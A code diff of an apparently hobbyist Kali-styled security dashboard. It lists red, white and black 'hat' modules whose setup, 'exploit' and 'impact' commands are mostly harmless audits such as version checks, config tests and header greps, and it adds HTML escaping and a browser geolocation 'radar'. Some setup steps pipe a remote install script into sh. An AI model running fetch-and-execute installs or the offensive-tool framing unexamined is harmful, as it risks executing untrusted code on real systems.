+            { id: 50, theater: 'white', code: "SGM", color: "#00f2ff", category: "DETECTION ENGINEERING", filter: "RECON", name: "50. Sigma Rule Check", setup: "sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install sigma-cli || (sudo mkdir -p /opt/sigma && sudo chown -R $USER:$USER /opt/sigma && python3 -m venv /opt/sigma/.venv && /opt/sigma/.venv/bin/pip install -q sigma-cli))", exploit: "sigma --version", impact: "ls -la /opt/rules/sigma 2>/dev/null || true" },
+            { id: 51, theater: 'white', code: "SUR", color: "#00f2ff", category: "NETWORK TELEMETRY", filter: "RECON", name: "51. Suricata Config Test", setup: "sudo apt-get update && sudo apt-get install -y suricata", exploit: "sudo suricata -T -c /etc/suricata/suricata.yaml", impact: "tail -n 10 /var/log/suricata/eve.json 2>/dev/null || true" },
+            { id: 52, theater: 'white', code: "SYF", color: "#00f2ff", category: "CONTAINER HARDENING", filter: "LATERAL", name: "52. Syft SBOM Export", setup: "sudo apt-get update && (sudo apt-get install -y syft || (curl -sSfL https://raw.githubusercontent.com/anchore/syft/main/install.sh | sh -s -- -b /usr/local/bin))", exploit: "syft alpine:latest -o table | head -n 15", impact: "syft version" },
+            { id: 53, theater: 'red', code: "HTX", color: "#ff2a51", category: "SURFACE INVENTORY", filter: "RECON", name: "53. Httpx Status Audit",
+              setup: `sudo apt-get update && (sudo apt-get install -y httpx-toolkit || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install -v github.com/projectdiscovery/httpx/cmd/httpx@latest)) && ${GO_PATH_ENSURE}`,
+              exploit: "echo https://lab.local | httpx -sc -silent", impact: "curl -sI https://lab.local | head -n 5" },
+            { id: 54, theater: 'red', code: "KRB", color: "#ff2a51", category: "IDENTITY & SMB AUDIT", filter: "EXPLOIT", name: "54. Krb5 Conf Check", setup: "sudo apt-get update && sudo apt-get install -y krb5-user", exploit: "cat /etc/krb5.conf | head -n 15", impact: "klist 2>/dev/null || true" },
+            { id: 55, theater: 'red', code: "UFW", color: "#ff2a51", category: "ROUTING & PIVOT AUDIT", filter: "LATERAL", name: "55. UFW Policy Check", setup: "sudo apt-get update && sudo apt-get install -y ufw", exploit: "sudo ufw status verbose", impact: "sudo ufw status numbered" },
+            { id: 56, theater: 'red', code: "AWS", color: "#ff2a51", category: "CLOUD POSTURE", filter: "RECON", name: "56. IAM Access Audit", setup: "sudo apt-get update && sudo apt-get install -y awscli", exploit: "aws --version", impact: "aws sts get-caller-identity 2>/dev/null || true" },
+            { id: 57, theater: 'red', code: "DBN", color: "#ff2a51", category: "CONTAINER HARDENING", filter: "LATERAL", name: "57. Docker Info Audit", setup: "sudo apt-get update && sudo apt-get install -y docker.io", exploit: "docker info --format '{{.SecurityOptions}}' 2>/dev/null || true", impact: "docker ps --format '{{.Names}}' 2>/dev/null || true" },
+            { id: 58, theater: 'black', code: "SSHD", color: "#ff9100", category: "AUTH & LOCKOUT AUDIT", filter: "CRACK", name: "58. SSHD Cipher Audit", setup: "sudo apt-get update && sudo apt-get install -y openssh-server", exploit: "sudo sshd -T | grep ciphers", impact: "sudo sshd -t" },
+            { id: 59, theater: 'black', code: "BCR", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "59. Hash Prefix Check", setup: "sudo apt-get update && sudo apt-get install -y coreutils", exploit: "head -n 3 /tmp/hashes.txt", impact: "wc -l /tmp/hashes.txt" },
+            { id: 60, theater: 'black', code: "STR", color: "#ff9100", category: "BINARY ANALYSIS", filter: "RECON", name: "60. Strings Triage", setup: "sudo apt-get update && sudo apt-get install -y binutils", exploit: "strings -n 8 /tmp/target.bin | head -n 15", impact: "file /tmp/target.bin" },
+            { id: 61, theater: 'black', code: "CRL", color: "#ff9100", category: "PKI GOVERNANCE", filter: "EXPLOIT", name: "61. CRL Date Check", setup: "sudo apt-get update && sudo apt-get install -y openssl", exploit: "openssl crl -in /etc/ssl/crl.pem -noout -nextupdate 2>/dev/null || true", impact: "ls -la /etc/ssl/certs | head -n 10" },
+            { id: 62, theater: 'black', code: "CORS", color: "#ff9100", category: "TOKEN HYGIENE", filter: "EXPLOIT", name: "62. CORS Header Check", setup: "sudo apt-get update && sudo apt-get install -y curl", exploit: "curl -sI https://lab.local | grep -i access-control", impact: "curl -sI https://lab.local | head -n 5" },
+            { id: 63, theater: 'white', code: "AUD", color: "#00f2ff", category: "RUNTIME DEFENSE", filter: "RECON", name: "63. Auditctl Rules Check", setup: "sudo apt-get update && sudo apt-get install -y auditd", exploit: "sudo auditctl -l", impact: "sudo auditctl -s" },
+            { id: 64, theater: 'white', code: "IMG", color: "#00f2ff", category: "MEMORY FORENSICS", filter: "RECON", name: "64. Disk Image Check", setup: "sudo apt-get update && sudo apt-get install -y file", exploit: "file /tmp/disk.img", impact: "sha256sum /tmp/disk.img" },
+            { id: 65, theater: 'white', code: "JRN", color: "#00f2ff", category: "DETECTION ENGINEERING", filter: "RECON", name: "65. Journald Auth Check", setup: "sudo apt-get update && sudo apt-get install -y systemd", exploit: "journalctl -u ssh -n 10 --no-pager", impact: "systemctl is-active systemd-journald" },
+            { id: 66, theater: 'white', code: "TCP", color: "#00f2ff", category: "NETWORK TELEMETRY", filter: "RECON", name: "66. Tcpdump Cap Check", setup: "sudo apt-get update && sudo apt-get install -y tcpdump", exploit: "tcpdump --version | head -n 2", impact: "ip -br link" },
+            { id: 67, theater: 'white', code: "CSG", color: "#00f2ff", category: "CONTAINER HARDENING", filter: "LATERAL", name: "67. Cosign Version Check",
+              setup: `sudo apt-get update && (sudo apt-get install -y cosign || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install github.com/sigstore/cosign/v2/cmd/cosign@latest)) && ${GO_PATH_ENSURE}`,
+              exploit: "cosign version", impact: "ls -la /opt/cosign.pub 2>/dev/null || true" },
+            { id: 68, theater: 'red', code: "NBU", color: "#ff2a51", category: "SURFACE INVENTORY", filter: "RECON", name: "68. Naabu Port Check",
+              setup: `sudo apt-get update && (sudo apt-get install -y naabu || (sudo apt-get install -y libpcap-dev && (command -v go >/dev/null || sudo apt-get install -y golang-go) && go install -v github.com/projectdiscovery/naabu/v2/cmd/naabu@latest)) && ${GO_PATH_ENSURE}`,
+              exploit: "naabu -version", impact: "ss -tulnp" },
+            { id: 69, theater: 'red', code: "LDP", color: "#ff2a51", category: "IDENTITY & SMB AUDIT", filter: "EXPLOIT", name: "69. LDAP Base Check", setup: "sudo apt-get update && sudo apt-get install -y ldap-utils", exploit: "ldapsearch -x -H ldap://10.10.10.10 -s base 2>/dev/null || true", impact: "ss -tnp | grep 636 || true" },
+            { id: 70, theater: 'red', code: "PXC", color: "#ff2a51", category: "ROUTING & PIVOT AUDIT", filter: "LATERAL", name: "70. Proxychains Conf", setup: "sudo apt-get update && (sudo apt-get install -y proxychains4 || sudo apt-get install -y proxychains)", exploit: "tail -n 10 /etc/proxychains4.conf 2>/dev/null || true", impact: "command -v proxychains4 || command -v proxychains" },
+            { id: 71, theater: 'red', code: "IAM", color: "#ff2a51", category: "CLOUD POSTURE", filter: "RECON", name: "71. IAM Roles Check", setup: "sudo apt-get update && sudo apt-get install -y awscli", exploit: "aws iam list-roles --max-items 5 2>/dev/null || true", impact: "date -u" },
+            { id: 72, theater: 'red', code: "KUB", color: "#ff2a51", category: "CONTAINER HARDENING", filter: "LATERAL", name: "72. Kubectl Auth Check", setup: "sudo apt-get update && (sudo apt-get install -y kubectl || (curl -fsSL \"https://dl.k8s.io/release/$(curl -fsSL https://dl.k8s.io/release/stable.txt)/bin/linux/amd64/kubectl\" -o /tmp/kubectl && sudo install -o root -g root -m 0755 /tmp/kubectl /usr/local/bin/kubectl))", exploit: "kubectl auth can-i --list 2>/dev/null || true", impact: "kubectl version --client" },
+            { id: 73, theater: 'black', code: "SUD", color: "#ff9100", category: "AUTH & LOCKOUT AUDIT", filter: "CRACK", name: "73. Sudoers Syntax Check", setup: "sudo apt-get update && sudo apt-get install -y sudo", exploit: "sudo visudo -c", impact: "ls -la /etc/sudoers.d" },
+            { id: 74, theater: 'black', code: "SHD", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "74. Shadow Mode Check", setup: "sudo apt-get update && sudo apt-get install -y coreutils", exploit: "stat -c '%a %n' /etc/passwd /etc/shadow", impact: "id" },
+            { id: 75, theater: 'black', code: "R2", color: "#ff9100", category: "BINARY ANALYSIS", filter: "RECON", name: "75. Radare2 Info Check", setup: "sudo apt-get update && sudo apt-get install -y radare2", exploit: "r2 -v | head -n 1", impact: "sha256sum /tmp/target.bin" },
+            { id: 76, theater: 'black', code: "CAC", color: "#ff9100", category: "PKI GOVERNANCE", filter: "EXPLOIT", name: "76. CA Store Check", setup: "sudo apt-get update && sudo apt-get install -y ca-certificates", exploit: "ls /usr/local/share/ca-certificates", impact: "sudo update-ca-certificates --fresh 2>/dev/null || true" },
+            { id: 77, theater: 'black', code: "RLM", color: "#ff9100", category: "TOKEN HYGIENE", filter: "EXPLOIT", name: "77. Rate Header Check", setup: "sudo apt-get update && sudo apt-get install -y curl", exploit: "curl -sI https://lab.local | grep -iE 'ratelimit|retry-after'", impact: "curl -sI https://lab.local | head -n 3" }
         ];
 
         function setTheater(theater) {
@@ -1028,15 +720,15 @@
             card.onclick = () => { playBlip(); selectTool(tool.id); };
 
             card.innerHTML = `
-                <div class="tool-badge" style="color:${tool.color};border-color:${tool.color}">${tool.code}</div>
+                <div class="tool-badge" style="color:${tool.color};border-color:${tool.color}">${escapeHtml(tool.code)}</div>
                 <div class="tool-main">
                     <div class="tool-top">
-                        <div class="tool-title">${tool.name}</div>
+                        <div class="tool-title">${escapeHtml(tool.name)}</div>
                         <button type="button" class="pin-btn ${isPinned ? 'pinned' : ''}" title="Pin module" onclick="togglePinTool(event, ${tool.id})">${isPinned ? '★' : '☆'}</button>
                     </div>
                     <div class="tool-tags">
-                        <span class="risk-pill ${riskClass}">${meta.risk}</span>
-                        <span>${meta.tag}</span>
+                        <span class="risk-pill ${riskClass}">${escapeHtml(meta.risk)}</span>
+                        <span>${escapeHtml(meta.tag)}</span>
                     </div>
                 </div>
             `;
@@ -1114,6 +806,12 @@
             displayTerminalContent();
         }
 
+        function getPhaseCommand(tool) {
+            if (currentPhase === 'setup') return dxResolveSetupCmd(tool);
+            if (currentPhase === 'impact') return dxResolveImpactCmd(tool);
+            return tool[currentPhase];
+        }
+
         function displayTerminalContent() {
             const tool = arsenal.find(t => t.id === selectedToolId) || arsenal[0];
             const key = `${tool.id}:${activeTheater}:${currentPhase}`;
@@ -1121,55 +819,54 @@
             if (key === lastTerminalKey) return;
             lastTerminalKey = key;
 
-            const phaseContent = currentPhase === 'setup' ? dxResolveSetupCmd(tool) : currentPhase === 'impact' ? dxResolveImpactCmd(tool) : tool[currentPhase];
+            const phaseContent = getPhaseCommand(tool);
             const rawContent = `[MODULE: ${tool.name}]\n[THEATER: ${activeTheater.toUpperCase()} HAT]\n[PHASE: ${currentPhase.toUpperCase()}]\n\n` + phaseContent;
-            document.getElementById('terminalScreen').innerHTML = rawContent
+            document.getElementById('terminalScreen').innerHTML = escapeHtml(rawContent)
                 .replace(/(#.+)/g, '<span class="cmd-comment">$1</span>')
-                .replace(/(\b(?:sudo|apt|systemctl|curl|git|chmod|mkdir|pip|pipx|gzip|update-alternatives|usermod|openssl|msfconsole|nmap|sqlmap|hydra|john|hashcat|python3|nc|socat|gobuster|tshark|nikto|sliver-client|proxy|ip|nxc|ghidra|r2|readelf|certipy|pypykatz|falco|journalctl|vol|wazuh-agent|zeek|zeek-cut|grep|head|tail|cat|ls|shred|sha256sum|checksec)\b)/g, '<span class="cmd-green">$1</span>')
+                .replace(/(\b(?:sudo|apt-get|apt|systemctl|curl|git|chmod|mkdir|pip|pipx|gzip|openssl|msfconsole|nmap|sqlmap|hydra|john|hashcat|python3|nc|socat|gobuster|tshark|nikto|sliver-client|ip|nxc|ghidra|r2|readelf|certipy|pypykatz|falco|journalctl|vol|wazuh-agent|zeek|zeek-cut|grep|head|tail|cat|ls|shred|sha256sum|kubectl)\b)/g, '<span class="cmd-green">$1</span>')
                 .replace(/(\[.+?\])/g, '<span class="cmd-highlight">$1</span>');
         }
 
-        function copyCurrentScript() {
+        async function copyCurrentScript() {
             playExec();
-            const tool = arsenal.find(t => t.id === selectedToolId);
-            const content = currentPhase === 'setup' ? dxResolveSetupCmd(tool) : currentPhase === 'impact' ? dxResolveImpactCmd(tool) : tool[currentPhase];
-            navigator.clipboard?.writeText(content);
+            const tool = arsenal.find(t => t.id === selectedToolId) || arsenal[0];
+            const ok = await writeClipboard(getPhaseCommand(tool));
             const btn = document.getElementById('copyBtn');
-            btn.innerText = "COPIED!";
+            btn.innerText = ok ? "COPIED!" : "FAILED";
             setTimeout(() => (btn.innerText = "COPY SCRIPT"), 1500);
+        }
+
+        function downloadBlob(filename, mime, content) {
+            const blob = new Blob([content], { type: mime });
+            const url = URL.createObjectURL(blob);
+            const link = document.createElement('a');
+            link.href = url;
+            link.download = filename;
+            link.click();
+            setTimeout(() => URL.revokeObjectURL(url), 1000);
         }
 
         function exportAsBashScript() {
             playExec();
-            const tool = arsenal.find(t => t.id === selectedToolId);
-            const content = currentPhase === 'setup' ? dxResolveSetupCmd(tool) : currentPhase === 'impact' ? dxResolveImpactCmd(tool) : tool[currentPhase];
-            const blob = new Blob([`#!/usr/bin/env bash\n# Module: ${tool.name}\n\n${content}\n`], { type: 'text/x-shellscript' });
-            const link = document.createElement('a');
-            link.href = URL.createObjectURL(blob);
-            link.download = `${tool.code.toLowerCase()}_${currentPhase}.sh`;
-            link.click();
+            const tool = arsenal.find(t => t.id === selectedToolId) || arsenal[0];
+            downloadBlob(`${tool.code.toLowerCase()}_${currentPhase}.sh`, 'text/x-shellscript', `#!/usr/bin/env bash\n# Module: ${tool.name}\n\n${getPhaseCommand(tool)}\n`);
         }
 
         function exportAsMarkdown() {
             playExec();
-            const tool = arsenal.find(t => t.id === selectedToolId);
-            const content = currentPhase === 'setup' ? dxResolveSetupCmd(tool) : currentPhase === 'impact' ? dxResolveImpactCmd(tool) : tool[currentPhase];
-            const blob = new Blob([`# ${tool.name}\n\n\`\`\`bash\n${content}\n\`\`\`\n`], { type: 'text/markdown' });
-            const link = document.createElement('a');
-            link.href = URL.createObjectURL(blob);
-            link.download = `${tool.code.toLowerCase()}_${currentPhase}.md`;
-            link.click();
+            const tool = arsenal.find(t => t.id === selectedToolId) || arsenal[0];
+            downloadBlob(`${tool.code.toLowerCase()}_${currentPhase}.md`, 'text/markdown', `# ${tool.name}\n\n\`\`\`bash\n${getPhaseCommand(tool)}\n\`\`\`\n`);
         }
 
         function runSimulation() {
             playExec();
             const screen = document.getElementById('terminalScreen');
-            const tool = arsenal.find(t => t.id === selectedToolId);
+            const tool = arsenal.find(t => t.id === selectedToolId) || arsenal[0];
             screen.innerHTML += `\n\n<span class='cmd-amber'>[INITIATING SIMULATION ENGINE...]</span>\n`;
             const logs = [
                 "[+] Allocating virtual memory socket: DX08-KALI",
                 `[+] Theater locked: ${activeTheater.toUpperCase()} HAT`,
-                "[+] Executing sequence: " + tool.name,
+                `[+] Executing sequence: ${escapeHtml(tool.name)}`,
                 "[STATUS] Response verified."
             ];
             logs.forEach((log, idx) => setTimeout(() => {
@@ -1183,7 +880,6 @@
             const lockBtn = document.getElementById('radarLockBtn');
             const stopBtn = document.getElementById('radarStopBtn');
             if (!lockBtn || !stopBtn) return;
-
             if (mode === 'scanning' || mode === 'locked') {
                 stopBtn.classList.remove('is-hidden');
                 lockBtn.classList.add('is-tracking');
@@ -1209,22 +905,11 @@
             const tzEl = document.getElementById('radarTz');
             let score = 100;
             const flags = [...spoofFlags];
-
-            const localTz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown';
-            tzEl.textContent = localTz;
-
+            tzEl.textContent = Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown';
             if (bestFix) {
-                const isExactInt = Number.isInteger(bestFix.accuracy) && bestFix.accuracy <= 5;
-                if (isExactInt) {
-                    score -= 25;
-                    flags.push('SYNTHETIC ACC');
-                }
-                if (bestFix.altitude === 0 && bestFix.speed === 0) {
-                    score -= 10;
-                    flags.push('STATIC ALT=0');
-                }
+                if (Number.isInteger(bestFix.accuracy) && bestFix.accuracy <= 5) { score -= 25; flags.push('SYNTHETIC ACC'); }
+                if (bestFix.altitude === 0 && bestFix.speed === 0) { score -= 10; flags.push('STATIC ALT=0'); }
             }
-
             score = Math.max(0, score);
             banner.className = 'trust-banner ' + (score >= 80 ? 'ok' : score >= 50 ? 'warn' : 'bad');
             const verdict = score >= 80 ? 'VERIFIED' : score >= 50 ? 'CHECK' : 'SPOOF SUSPECTED';
@@ -1234,35 +919,17 @@
         async function resolvePlaceName(lat, lon) {
             const key = `${lat.toFixed(3)},${lon.toFixed(3)}`;
             if (key === lastGeocodeKey && lastGeocodeLabel) return lastGeocodeLabel;
-
             const seq = ++geocodeSeq;
             let label = lastGeocodeLabel || 'Coords only';
-
             try {
-                const res = await fetch(
-                    `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lon}&zoom=17`,
-                    { headers: { 'Accept': 'application/json' } }
-                );
+                const res = await fetch(`https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lon}&zoom=17`, { headers: { 'Accept': 'application/json' } });
                 if (res.ok) {
                     const data = await res.json();
                     const a = data.address || {};
-                    const parsed = [a.road || a.suburb || a.neighbourhood, a.city || a.county || a.state_district, a.state]
-                        .filter(Boolean).slice(0, 3).join(', ');
+                    const parsed = [a.road || a.suburb || a.neighbourhood, a.city || a.county || a.state_district, a.state].filter(Boolean).slice(0, 3).join(', ');
                     if (parsed) label = parsed;
                 }
-            } catch (_) {
-                try {
-                    const fb = await fetch(
-                        `https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lon}&localityLanguage=en`
-                    );
-                    if (fb.ok) {
-                        const d = await fb.json();
-                        const parsed = [d.locality || d.city, d.principalSubdivision, d.countryCode].filter(Boolean).join(', ');
-                        if (parsed) label = parsed;
-                    }
-                } catch (_) {}
-            }
-
+            } catch (_) {}
             if (seq !== geocodeSeq) return lastGeocodeLabel || label;
             lastGeocodeKey = key;
             lastGeocodeLabel = label;
@@ -1273,14 +940,8 @@
             const blip = document.getElementById('radarBlip');
             const ring = document.getElementById('radarAccRing');
             const radius = Math.max(10, Math.min(72, Math.round(accuracy / 5)));
-
-            blip.setAttribute('cx', '92');
-            blip.setAttribute('cy', '92');
-            blip.setAttribute('opacity', '1');
-            ring.setAttribute('cx', '92');
-            ring.setAttribute('cy', '92');
-            ring.setAttribute('r', String(radius));
-            ring.setAttribute('opacity', '0.85');
+            blip.setAttribute('cx', '92'); blip.setAttribute('cy', '92'); blip.setAttribute('opacity', '1');
+            ring.setAttribute('cx', '92'); ring.setAttribute('cy', '92'); ring.setAttribute('r', String(radius)); ring.setAttribute('opacity', '0.85');
         }
 
         function requestLocationRadar() {
@@ -1294,90 +955,51 @@
             const sweep = document.getElementById('radarSweepGroup');
             const ping = document.getElementById('radarPing');
 
-            if (!navigator.geolocation) {
-                status.textContent = 'GPS UNSUPPORTED';
-                tag.textContent = 'ERR';
-                setRadarControlsState('idle');
-                return;
-            }
-
+            if (!navigator.geolocation) { status.textContent = 'GPS UNSUPPORTED'; tag.textContent = 'ERR'; setRadarControlsState('idle'); return; }
             stopLocationRadar(false);
-            bestFix = null;
-            spoofFlags = [];
+            bestFix = null; spoofFlags = [];
             playExec();
-            status.textContent = 'SCANNING...';
-            tag.textContent = 'LIVE';
-            tag.style.color = 'var(--green)';
-            sweep.classList.remove('paused');
-            ping.classList.add('active');
-            setRadarControlsState('scanning');
+            status.textContent = 'SCANNING...'; tag.textContent = 'LIVE'; tag.style.color = 'var(--green)';
+            sweep.classList.remove('paused'); ping.classList.add('active'); setRadarControlsState('scanning');
 
-            radarWatchId = navigator.geolocation.watchPosition(
-                async pos => {
-                    const { latitude, longitude, accuracy, speed, altitude } = pos.coords;
-                    const now = Date.now();
-
-                    if (bestFix) {
-                        const dist = haversineMeters(bestFix.latitude, bestFix.longitude, latitude, longitude);
-                        const dtSec = Math.max(0.5, (now - bestFix.ts) / 1000);
-                        const impliedKmh = (dist / dtSec) * 3.6;
-
-                        if (dist > 500 && impliedKmh > 300) {
-                            spoofFlags.push('TELEPORT DETECTED');
-                            status.textContent = 'TELEPORT REJECTED';
-                            evaluateTrustScore();
-                            return;
-                        }
-                        if (accuracy > bestFix.accuracy * 2.5 && accuracy > 150) {
-                            status.textContent = 'GLITCH FILTERED';
-                            return;
-                        }
+            radarWatchId = navigator.geolocation.watchPosition(async pos => {
+                const { latitude, longitude, accuracy, speed, altitude } = pos.coords;
+                const now = Date.now();
+                if (bestFix) {
+                    const dist = haversineMeters(bestFix.latitude, bestFix.longitude, latitude, longitude);
+                    const dtSec = Math.max(0.5, (now - bestFix.ts) / 1000);
+                    if (dist > 500 && (dist / dtSec) * 3.6 > 300) {
+                        spoofFlags.push('TELEPORT DETECTED'); status.textContent = 'TELEPORT REJECTED'; evaluateTrustScore(); return;
                     }
-
-                    bestFix = { latitude, longitude, accuracy, speed, altitude, ts: now };
-                    lastFixAt = now;
-                    playBlip();
-
-                    status.textContent = accuracy <= 35 ? 'PINPOINT LOCK' : 'LOCKED (TRACKING)';
-                    setRadarControlsState('locked');
-                    coords.textContent = `${latitude.toFixed(5)}, ${longitude.toFixed(5)}`;
-                    acc.textContent = `±${Math.round(accuracy)}m`;
-
-                    const spd = speed != null && !Number.isNaN(speed) ? `${(speed * 3.6).toFixed(1)}km/h` : '0km/h';
-                    const alt = altitude != null && !Number.isNaN(altitude) ? `${Math.round(altitude)}m` : '--';
-                    kin.textContent = `${spd} / ${alt}`;
-
-                    positionBlip(accuracy);
-                    mapLink.href = `https://www.google.com/maps?q=${latitude},${longitude}`;
-                    mapLink.style.display = 'inline';
-
-                    const resolved = await resolvePlaceName(latitude, longitude);
-                    place.textContent = resolved;
-                    lastRadarText = `RADAR LOCK | ${resolved} | ${latitude.toFixed(5)}, ${longitude.toFixed(5)} | ±${Math.round(accuracy)}m`;
-                    evaluateTrustScore();
-                },
-                err => {
-                    status.textContent = err.code === 1 ? 'PERMISSION DENIED' : `ERROR (${err.code})`;
-                    tag.textContent = 'BLOCKED';
-                    tag.style.color = 'var(--accent)';
-                    place.textContent = 'BLOCKED';
-                    coords.textContent = '-- , --';
-                    acc.textContent = '--';
-                    kin.textContent = '--';
-                    sweep.classList.add('paused');
-                    ping.classList.remove('active');
-                    mapLink.style.display = 'none';
-                    setRadarControlsState('idle');
-                },
-                { enableHighAccuracy: true, maximumAge: 5000, timeout: 15000 }
-            );
+                    if (accuracy > bestFix.accuracy * 2.5 && accuracy > 150) { status.textContent = 'GLITCH FILTERED'; return; }
+                }
+                bestFix = { latitude, longitude, accuracy, speed, altitude, ts: now };
+                lastFixAt = now;
+                playBlip();
+                status.textContent = accuracy <= 35 ? 'PINPOINT LOCK' : 'LOCKED (TRACKING)';
+                setRadarControlsState('locked');
+                coords.textContent = `${latitude.toFixed(5)}, ${longitude.toFixed(5)}`;
+                acc.textContent = `±${Math.round(accuracy)}m`;
+                const spd = speed != null && !Number.isNaN(speed) ? `${(speed * 3.6).toFixed(1)}km/h` : '0km/h';
+                const alt = altitude != null && !Number.isNaN(altitude) ? `${Math.round(altitude)}m` : '--';
+                kin.textContent = `${spd} / ${alt}`;
+                positionBlip(accuracy);
+                mapLink.href = `https://www.google.com/maps?q=${latitude},${longitude}`;
+                mapLink.style.display = 'inline';
+                const resolved = await resolvePlaceName(latitude, longitude);
+                place.textContent = resolved;
+                lastRadarText = `RADAR LOCK | ${resolved} | ${latitude.toFixed(5)}, ${longitude.toFixed(5)} | ±${Math.round(accuracy)}m`;
+                evaluateTrustScore();
+            }, err => {
+                status.textContent = err.code === 1 ? 'PERMISSION DENIED' : `ERROR (${err.code})`;
+                tag.textContent = 'BLOCKED'; tag.style.color = 'var(--accent)';
+                place.textContent = 'BLOCKED'; coords.textContent = '-- , --'; acc.textContent = '--'; kin.textContent = '--';
+                sweep.classList.add('paused'); ping.classList.remove('active'); mapLink.style.display = 'none'; setRadarControlsState('idle');
+            }, { enableHighAccuracy: true, maximumAge: 5000, timeout: 15000 });
         }
 
         function stopLocationRadar(resetStatus = true) {
-            if (radarWatchId !== null) {
-                navigator.geolocation.clearWatch(radarWatchId);
-                radarWatchId = null;
-            }
+            if (radarWatchId !== null) { navigator.geolocation.clearWatch(radarWatchId); radarWatchId = null; }
             document.getElementById('radarSweepGroup').classList.add('paused');
             document.getElementById('radarPing').classList.remove('active');
             if (resetStatus) {
@@ -1388,11 +1010,11 @@
             }
         }
 
-        function copyRadarIntel() {
+        async function copyRadarIntel() {
             const payload = lastRadarText || document.getElementById('radarCoords').textContent;
-            navigator.clipboard?.writeText(payload);
+            const ok = await writeClipboard(payload);
             const btn = document.getElementById('copyRadarBtn');
-            btn.innerText = 'COPIED';
+            btn.innerText = ok ? 'COPIED' : 'FAILED';
             setTimeout(() => (btn.innerText = 'COPY INTEL'), 1200);
         }
 
@@ -1402,7 +1024,7 @@
             const val = input.value.trim().toLowerCase();
             if (!val) return;
             const screen = document.getElementById('terminalScreen');
-            screen.innerHTML += `\n\n<span class="cmd-green">kali@darkxcyberxz:~$</span> ${val}\n`;
+            screen.innerHTML += `\n\n<span class="cmd-green">kali@darkxcyberxz:~$</span> ${escapeHtml(val)}\n`;
             if (val === 'clear') { lastTerminalKey = ''; displayTerminalContent(); }
             else if (val === 'simulate') runSimulation();
             else if (val === 'radar') requestLocationRadar();
